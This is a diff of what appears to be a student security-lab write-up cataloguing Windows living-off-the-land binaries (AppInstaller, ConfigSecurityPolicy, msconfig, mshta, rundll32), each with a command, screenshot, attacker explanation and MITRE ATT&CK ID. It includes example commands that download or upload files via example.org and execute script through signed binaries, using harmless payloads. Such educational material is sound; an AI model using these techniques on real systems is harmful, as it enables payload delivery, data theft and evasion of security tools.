@@ -20,6 +20,7 @@
    *  `change.exe champuser`
 * a screenshot of YOUR output:
 
+<img width="734" height="188" alt="image" src="https://github.com/user-attachments/assets/6161d259-7ab8-47bd-b9f8-0cfb53113ee4" />
 
 ***
 
@@ -34,6 +35,7 @@
    *  `start ms-appinstaller://?source=https://www.example.org/file.exe`
 * a screenshot of YOUR output:
 
+<img width="586" height="64" alt="image" src="https://github.com/user-attachments/assets/d6adfa07-58a1-4f22-88bf-69ed5ef7f50e" />
 
 ***
 
@@ -43,46 +45,46 @@
     * Ingress Tool Transfer: **T1105**
 * [Source](https://lolbas-project.github.io/lolbas/Binaries/AppInstaller/)
 
-### 4: 🌻`ConfigSecurityPolicy.exe`🌻
+### 4: 🌻`msconfig.exe`🌻
 * The exact command you ran:
- * Upload:
-   *  `ConfigSecurityPolicy.exe C:\Windows\Temp\file.ext https://www.example.org/file.ext`
- * Download
-   *  `ConfigSecurityPolicy.exe https://www.example.org/file.ext`
+  * `msconfig.exe`
 
 * a screenshot of YOUR output:
 
+<img width="553" height="295" alt="image" src="https://github.com/user-attachments/assets/3cf45800-e5bb-4017-808c-e1dbaca65fa4" />
 
 ***
 
 * An explanation paragraph describing what the output reveals to an attacker (reference specific fields from your output):
-   * Attackers can use `ConfigSecurityPolicy` to download malicious payloads or upload data without triggering security alarms.
+   * Attackers can use `msconfig` to disable security tools and modify startup items.
 * The MITRE ATT&CK technique ID:
-    * Exfiltration Over Web Service: **T1567**
-* 
+    * **T1562**
 
-### 5: 🌻``🌻
+
+### 5: 🌻`mshta.exe`🌻
 1. The exact command you ran:
-   *  ``
+   *  `mshta.exe vbscript:Execute("MsgBox ""Hello"":close")`
 2. a screenshot of YOUR output:
+
+<img width="512" height="215" alt="image" src="https://github.com/user-attachments/assets/7ad0f0de-a33a-4d9d-93de-ae21a137466d" />
+
+***
+
+3. An explanation paragraph describing what the output reveals to an attacker (reference specific fields from your output):
+   * This command allows attackers to execute VBScript through a legitimate Windows binary.
+4. The MITRE ATT&CK technique ID:
+    * **T1218.005**
+
+### 6: 🌻`rundll32.exe`🌻
+1. The exact command you ran:
+   *  `rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";alert("test")`
+2. a screenshot of YOUR output:
+<img width="610" height="86" alt="image" src="https://github.com/user-attachments/assets/3e97fd2f-8470-4b5d-9b28-54376b5fc921" />
 
 
 ***
 
 3. An explanation paragraph describing what the output reveals to an attacker (reference specific fields from your output):
-   * 
+   * This command allows attackers to execute code through a legitimate DLL loader.
 4. The MITRE ATT&CK technique ID:
-    * : ** **
-
-### 6: 🌻``🌻
-1. The exact command you ran:
-   *  ``
-2. a screenshot of YOUR output:
-
-
-***
-
-3. An explanation paragraph describing what the output reveals to an attacker (reference specific fields from your output):
-   * 
-4. The MITRE ATT&CK technique ID:
-    * : ** **
+    * **T1218.011**
